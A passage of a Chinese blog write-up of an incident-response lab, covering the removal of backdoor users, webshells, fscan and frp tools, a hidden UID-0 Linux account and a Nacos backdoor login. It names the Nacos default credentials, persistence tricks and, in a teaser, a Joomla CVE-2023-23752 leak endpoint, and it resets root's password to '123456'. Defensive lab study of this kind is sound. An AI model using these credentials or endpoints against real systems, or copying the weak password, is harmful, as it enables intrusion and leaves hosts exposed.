+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Get-ChildItem</span> <span class="literal">-Path</span> C:\ <span class="literal">-Recurse</span> <span class="literal">-Include</span> *.exe <span class="literal">-ErrorAction</span> SilentlyContinue | <span class="built_in">Where-Object</span> &#123;<span class="variable">$_</span>.CreationTime <span class="operator">-gt</span> <span class="string">&quot;2025-12-24&quot;</span>&#125; | <span class="built_in">Select-Object</span> FullName, CreationTime</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796567101818-87aea4d9-7fd7-49a0-b52f-2e61306b4b6c.png"></p>
+<ul>
+<li><code>fscan.exe</code>：内网综合扫描工具，可以进行端口扫描、服务识别、漏洞探测等</li>
+<li><code>frpc.exe</code>：frp内网穿透客户端，用于建立反向代理隧道，将内网服务暴露到外网</li>
+</ul>
+<p>这两个工具的创建时间均晚于攻击者通过RDP登录的时间（<strong>13:32:17</strong>），说明它们是攻击者远程登录后上传的内网渗透工具包。</p>
+<p><strong>flag：flag{C:\Users\Administrator\Downloads}</strong></p>
+<h3 id="任务9"><a href="#任务9" class="headerlink" title="任务9"></a>任务9</h3><blockquote>
+<p><strong>清除攻击者用于权限维持添加的用户，清除完毕后前往C:\Users\Administrator\Desktop\flag\1.txt读取flag</strong></p>
+</blockquote>
+<p>使用以下命令删除该后门用户 <code>$system</code>：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">net user <span class="string">&quot;<span class="variable">$system</span>&quot;</span> /delete</span><br></pre></td></tr></table></figure>
+
+<p>或者使用PowerShell命令：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Remove-LocalUser</span> <span class="literal">-Name</span> <span class="string">&#x27;$system&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796568600652-e8e8cae7-5c86-4b53-86d8-db6dcc7d6771.png"></p>
+<p>读取flag：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796569051461-f75c8a2d-79ad-41f0-92da-a8879a86b073.png"></p>
+<p><strong>flag{d47cab4549e08c5227d2afd5d4e1a051}</strong></p>
+<h3 id="任务10"><a href="#任务10" class="headerlink" title="任务10"></a>任务10</h3><blockquote>
+<p><strong>清除攻击者上传的所有webshell，清除完毕后前往C:\Users\Administrator\Desktop\flag\2.txt读取flag</strong></p>
+</blockquote>
+<p>根据之前的日志分析，攻击者通过UEditor漏洞上传的webshell文件都位于 <code>C:\inetpub\wwwroot\plugins\Ueditor\net\upload\image\20251224\</code> 目录下，删除就行了，不多讲。</p>
+<p><strong>flag{31527b4001257a29c68c357a15376e59}</strong></p>
+<h3 id="任务11"><a href="#任务11" class="headerlink" title="任务11"></a>任务11</h3><blockquote>
+<p><strong>清除攻击者上传的所有恶意文件，清除完毕后前往C:\Users\Administrator\Desktop\flag\3.txt读取flag</strong></p>
+</blockquote>
+<p>删除刚刚的<code>fscan.exe</code>和<code>frpc.exe</code>就行了，都在 <code>C:\Users\Administrator\Downloads</code> 目录下。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796569658150-10ddc505-bd2c-4508-9c26-414fd334fdc9.png"></p>
+<p>里面全是恶意文件，整个删除。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796569846419-7fbc2e06-3f5e-4a48-b7c3-e5d1dc51a4a0.png"></p>
+<p><strong>flag{42a996202210e8572eebae2968f393db}</strong></p>
+<p>至此，Windows部分就完成了，下面考的就是内网中的Ubuntu机器了。</p>
+<hr>
+<h3 id="任务12"><a href="#任务12" class="headerlink" title="任务12"></a>任务12</h3><blockquote>
+<p><strong>通过前面排查的内网扫描结果以及攻击者上传的工具，攻击者对内网机器Ubuntu(DMZ2)进行了漏洞利用；根据线索在本地访问对应端口，攻击者为权限维持、后续获取更多信息，在web端新增了账号，提交该账号，提交示例：flag{user}</strong></p>
+</blockquote>
+<p>ssh连一下这台Ubuntu机器，不然不得劲：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh root@&lt;IP地址&gt;</span><br></pre></td></tr></table></figure>
+
+<p>然后看一下当前运行的进程和开放的端口。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">netstat -tlnp</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796652157801-83ff03ad-e22b-4408-9b72-a4f69913e1d7.png"></p>
+<p>发现8848端口运行着一个Java进程，大概率是Alibaba Nacos 默认端口。攻击者一般通过 Nacos 默认弱口令（<code>nacos / nacos</code>）或默认密钥认证绕过漏洞进入后台，并在“权限控制”里新建后门账号。浏览器访问 <code>http://&lt;UbuntuIP地址&gt;:8848/nacos</code>，正常加载出 Nacos 登录页面：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796652643494-2f5d87ca-28b3-47d8-ad10-e64074530876.png"></p>
+<p>然后使用默认账号和密码成功进入到了后台，在用户列表里面找到了system这个用户：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796652790802-df910003-a7c5-48f6-8fb4-b326af53ac98.png"></p>
+<p>这个账号名伪装成系统账号不易被发现，是典型的权限维持手法。</p>
+<p><strong>flag：flag{system}</strong></p>
+<h3 id="任务13"><a href="#任务13" class="headerlink" title="任务13"></a>任务13</h3><blockquote>
+<p><strong>攻击者先在web端获取到敏感信息，随后获取了终端权限，并写入了隐藏用户，提交其用户名，提交示例：flag{user}</strong></p>
+</blockquote>
+<p>在 Linux 系统中，攻击者通常通过直接向 <code>/etc/passwd</code> 写入 <strong><code>UID=0</code>（拥有 <code>root</code> 权限）</strong> 的账号或者将账号插入 <code>/etc/passwd</code> 中间位置来制造“隐藏用户”。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cat</span> /etc/passwd | grep -vE <span class="string">&quot;nologin|false|sync&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p><code>nologin|false|sync</code> 过滤掉的，正是系统中<strong>无法获得交互式命令行（不允许人工正常登录）的系统服务账号与特殊功能账号</strong>。具体到 Ubuntu 系统中，这三个条件分别过滤了以下几类用户：</p>
+<table>
+<thead>
+<tr>
+<th><strong>过滤条件</strong></th>
+<th><strong>对应的完整路径</strong></th>
+<th><strong>过滤掉的典型用户（Ubuntu 示例）</strong></th>
+<th><strong>作用与行为机制</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong><code>nologin</code></strong></td>
+<td><code>/usr/sbin/nologin</code> 或 <code>/sbin/nologin</code></td>
+<td><strong>绝大多数后台服务账号</strong>：如 <code>www-data</code>（Web 服务）、<code>sshd</code>、<code>daemon</code>、<code>nobody</code>、<code>systemd-resolve</code>、<code>mysql</code>、<code>redis</code> 等</td>
+<td>专为后台守护进程设置。进程需要以这些身份运行，从而实现权限隔离，但一旦有人尝试用 SSH 或 <code>su</code> 登录该账号，程序会提示 <code>&quot;This account is currently not available.&quot;</code> 并立即断开。</td>
+</tr>
+<tr>
+<td><strong><code>false</code></strong></td>
+<td><code>/bin/false</code></td>
+<td><strong>Debian&#x2F;Ubuntu 特有系统账号及受限账号</strong>：如 <code>_apt</code>（包管理器沙箱账号）、<code>syslog</code>、<code>uuidd</code>、<code>landscape</code> 等</td>
+<td><code>/bin/false</code> 是一个什么都不做、直接返回失败状态码 <code>1</code> 并退出的程序。效果与 <code>nologin</code> 相同（彻底禁止交互登录），只是连提示语都不输出，常用于早期 Unix 风格的系统账号或仅允许使用 FTP&#x2F;隧道的受限账号。</td>
+</tr>
+<tr>
+<td><strong><code>sync</code></strong></td>
+<td><code>/bin/sync</code></td>
+<td><strong>系统内置的 <code>sync</code> 账号</strong>（通常只有这一条：<code>sync:x:4:65534:...:/bin/sync</code>）</td>
+<td>历史遗留的特殊维护账号。切换到该账号时不会打开命令行，而是直接执行一次 <code>/bin/sync</code>（把内存缓冲区的数据强制写入磁盘）然后立刻退出，同样无法用于交互控制。</td>
+</tr>
+</tbody></table>
+<ul>
+<li><strong><code>-v</code>（Invert match，反向匹配）</strong>：只输出<strong>不包含</strong>匹配规则的行。平时直接用 <code>grep</code> 是“把符合条件的行找出来”，加上 <code>-v</code> 就变成了“把符合条件的行剔除掉”。</li>
+<li><strong><code>-E</code>（Extended regex，扩展正则表达式）</strong>：启用扩展正则语法（等价于旧命令 <code>egrep</code>）。开启后，正则里的 <code>|</code>（表示“或者”）、<code>()</code>、<code>+</code> 等符号可以直接生效，不需要在前面加反斜杠 <code>\</code> 转义。</li>
+</ul>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796655348036-70c6093b-2a93-4cdc-b4d3-fb6c9ee975f8.png"></p>
+<p>从输出结果来看，<code>sys-update</code> 具备典型的 Linux 后门账号特征：</p>
+<ul>
+<li><strong>越权配置（<code>0:0</code>）</strong>：UID 和 GID 均被篡改为 <code>0</code>，使其直接拥有与 <code>root</code> 完全一致的最高系统权限。</li>
+<li><strong>隐藏家目录（<code>/var/tmp/.sys</code>）</strong>：家目录被放在 <code>/var/tmp</code> 下以 <code>.</code> 开头的隐藏文件夹中，能避开常规目录浏览。</li>
+<li><strong>名称与 Shell 特征</strong>：利用 <code>sys-update</code> 伪装成系统更新账号，同时分配了 <code>/bin/bash</code> 以便随时交互登录。</li>
+</ul>
+<p>查看登录历史记录进一步确认（攻击者 ip 就是那个DMZ Windows服务器的IP地址）：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796655609188-cd12e9a4-e18d-443f-9d03-864ea4e9860c.png"></p>
+<p>**为什么显示为 <code>sys-upda</code>**：Linux 的 <code>last</code> 命令默认将用户名列限制为 8 个字符宽度，因此 <code>sys-update</code> 被自动截断显示为 <code>sys-upda</code>（加上 <code>-w</code> 参数运行 <code>last -w</code> 即可显示完整用户名）。</p>
+<p><strong>flag：flag{sys-update}</strong></p>
+<h3 id="任务14"><a href="#任务14" class="headerlink" title="任务14"></a>任务14</h3><blockquote>
+<p><strong>清除攻击者在web端新增的用户名后，前往&#x2F;var&#x2F;flag&#x2F;1文件中读取flag并提交</strong></p>
+</blockquote>
+<p>直接在后台把那个system用户删了就行：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796655936094-e7bd0678-1750-40e4-9594-46e0cff16047.png"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796655993896-f924237c-c0e4-461e-b8bf-b9fe40bf3548.png"></p>
+<h3 id="任务15"><a href="#任务15" class="headerlink" title="任务15"></a>任务15</h3><blockquote>
+<p><strong>清除攻击者在服务器新增的用户名所有信息，前往&#x2F;var&#x2F;flag&#x2F;2文件中读取flag并提交</strong></p>
+</blockquote>
+<p>首先尝试使用标准的userdel命令删除用户：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">userdel -r sys-update</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796656175405-076c66db-f8c0-4e1d-abd0-19d16f3e9c32.png"></p>
+<p>报错原因：</p>
+<ul>
+<li>这个错误的原因是攻击者创建的sys-update用户UID被设置为0，与root用户相同。</li>
+<li>PID为1的进程是系统初始化进程init&#x2F;systemd，它以UID 0运行。由于sys-update的UID也是0，系统误认为该用户正在被进程1使用，因此拒绝删除。</li>
+<li>这也是攻击者将UID设为0的另一个好处——除了获得root权限外，还能在一定程度上防止被简单删除。</li>
+</ul>
+<p>Linux用户信息主要存储在&#x2F;etc&#x2F;passwd和&#x2F;etc&#x2F;shadow两个文件中，使用sed命令直接删除对应的行：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sed -i <span class="string">&#x27;/^sys-update:/d&#x27;</span> /etc/passwd</span><br><span class="line">sed -i <span class="string">&#x27;/^sys-update:/d&#x27;</span> /etc/shadow</span><br></pre></td></tr></table></figure>
+
+<p>接下来删除该用户的家目录，攻击者将其设置为&#x2F;var&#x2F;tmp&#x2F;.sys这个隐藏目录：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">rm</span> -rf /var/tmp/.sys</span><br></pre></td></tr></table></figure>
+
+<p>最后验证清除是否成功：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">grep sys-update /etc/passwd</span><br><span class="line">grep sys-update /etc/shadow</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796657104908-16ddd873-a60f-4291-b376-d61cc7f04d5a.png"></p>
+<h3 id="任务16"><a href="#任务16" class="headerlink" title="任务16"></a>任务16</h3><blockquote>
+<p><strong>当前web端存在漏洞，先停止此web服务进程后，前往&#x2F;var&#x2F;flag&#x2F;3文件中读取flag并提交</strong></p>
+</blockquote>
+<p>刚刚我们就知道8848端口运行的Java进程的PID号是1019：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">kill</span> -9 1019</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796657442056-886639bb-815c-46d0-831b-b299a21fc498.png"></p>
+<h3 id="任务17"><a href="#任务17" class="headerlink" title="任务17"></a>任务17</h3><blockquote>
+<p><strong>攻击者通过web漏洞拿到了root账号密码，请修改密码后，前往&#x2F;var&#x2F;flag&#x2F;4文件中读取flag并提交</strong></p>
+</blockquote>
+<p>改一下密码：123456</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">passwd root</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796657770168-e4edc055-6527-49f9-b90a-ad9c72db853e.png"></p>
+<hr>
+<h2 id="0x03-总结"><a href="#0x03-总结" class="headerlink" title="0x03 总结"></a>0x03 总结</h2><p>做完这个靶场学到了不少东西，尤其是前面Windows服务器的部分，我对Windows系统了解得比Linux要浅薄（当然对Linux的了解也深入不到哪里去），打完这个靶场真的感觉了解得深入了一些。</p>
+<p>参考文章：<br><a target="_blank" rel="noopener" href="https://lpppp.xyz/posts/%E4%BB%BF%E7%9C%9Fdmz%E7%8E%AF%E5%A2%83%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94-%E7%AC%AC%E4%BA%8C%E5%B1%8Asolar%E6%9D%AF%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E6%8C%91%E6%88%98%E8%B5%9B/#%E4%BB%BB%E5%8A%A111">https://lpppp.xyz/posts/%E4%BB%BF%E7%9C%9Fdmz%E7%8E%AF%E5%A2%83%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94-%E7%AC%AC%E4%BA%8C%E5%B1%8Asolar%E6%9D%AF%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E6%8C%91%E6%88%98%E8%B5%9B/#%E4%BB%BB%E5%8A%A111</a></p>
+</article><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/Web%E5%AE%89%E5%85%A8/">Web安全</a><a class="post-meta__tags" href="/tags/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/">应急响应</a><a class="post-meta__tags" href="/tags/%E9%9D%B6%E5%9C%BA%E5%A4%8D%E7%8E%B0/">靶场复现</a></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/11/27/cve-2023-23752-joomla-rce/" title="记一次从 CVE-2023-23752 拿到数据库信息到 RCE 的全过程"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">记一次从 CVE-2023-23752 拿到数据库信息到 RCE 的全过程</div></div><div class="info-2"><div class="info-item-1">0x01 前言信息收集时发现一个站点使用的是 Joomla!。  这里先简单介绍一下 Joomla!： Joomla! 是一套免费开源的内容管理系统（CMS），基于 PHP 与 MVC（模型-视图-控制器） 架构开发，支持 MySQL、MariaDB 和 PostgreSQL 数据库。它于 2005 年 8 月从早期知名开源项目 Mambo 分叉（Fork）而来，长期稳居全球三大开源 CMS 之列，定位介于轻量易用的 WordPress 与高度工程化的 Drupal 之间。  Joomla 有不少历史漏洞，我抱着碰碰运气的想法测了一下，结果还真让我撞上了——Joomla! 4.x REST API 未授权访问与敏感信息泄露漏洞（CVE-2023-23752）。 0x02 漏洞原理漏洞利用机制：攻击者向接口 /api/index.php/v1/config/application?public=true 发起 GET 请求。Joomla! 4.0.0 ~ 4.2.7 的 Webservices API 在校验访问权限时存在逻辑缺陷，攻击者只需在 URL 中拼接 ?public=tr...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#0x01-%E5%89%8D%E8%A8%80"><span class="toc-text">0x01 前言</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#0x02-%E5%AE%9E%E6%88%98"><span class="toc-text">0x02 实战</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A11"><span class="toc-text">任务1</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A12"><span class="toc-text">任务2</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A13"><span class="toc-text">任务3</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A14"><span class="toc-text">任务4</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A15"><span class="toc-text">任务5</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A16"><span class="toc-text">任务6</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A17"><span class="toc-text">任务7</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A18"><span class="toc-text">任务8</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A19"><span class="toc-text">任务9</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A110"><span class="toc-text">任务10</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A111"><span class="toc-text">任务11</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A112"><span class="toc-text">任务12</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A113"><span class="toc-text">任务13</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A114"><span class="toc-text">任务14</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A115"><span class="toc-text">任务15</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A116"><span class="toc-text">任务16</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BB%BB%E5%8A%A117"><span class="toc-text">任务17</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#0x03-%E6%80%BB%E7%BB%93"><span class="toc-text">0x03 总结</span></a></li></ol></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly</a></span></div><div class="footer_custom_text"><div class="site-footer-data"><span>文章总数: 4 篇</span><span class="footer-separator">|</span><span>本站已运行: <span id="site-runtime">计算中...</span></span><span class="footer-separator">|</span><span>总访问量: <span id="busuanzi_value_site_pv"><i class="fa-solid fa-spinner fa-spin"></i></span> 次</span><span class="footer-separator">|</span><span>总访客数: <span id="busuanzi_value_site_uv"><i class="fa-solid fa-spinner fa-spin"></i></span> 人</span></div><script>(() => { function updateRuntime() { const start = new Date("2026-09-23T18:00:00+08:00"); const now = new Date(); const diff = Math.max(0, now - start); const d = Math.floor(diff / (1000 * 60 * 60 * 24)); const h = Math.floor((diff / (1000 * 60 * 60)) % 24); const m = Math.floor((diff / (1000 * 60)) % 60); const s = Math.floor((diff / 1000) % 60); const el = document.getElementById("site-runtime"); if (el) { el.textContent = `${d}天 ${h}时 ${m}分 ${s}秒`; } } updateRuntime(); setInterval(updateRuntime, 1000); })();</script></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><script src="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.14/dist/fancybox/fancybox.umd.min.js"></script><div class="js-pjax"></div><script src="/js/hero_bg.js?v=3"></script><script src="https://fastly.jsdelivr.net/gh/stevenjoezhang/live2d-widget@latest/autoload.js"></script><script async data-pjax src="https://cn.vercount.one/js"></script></div></body></html>
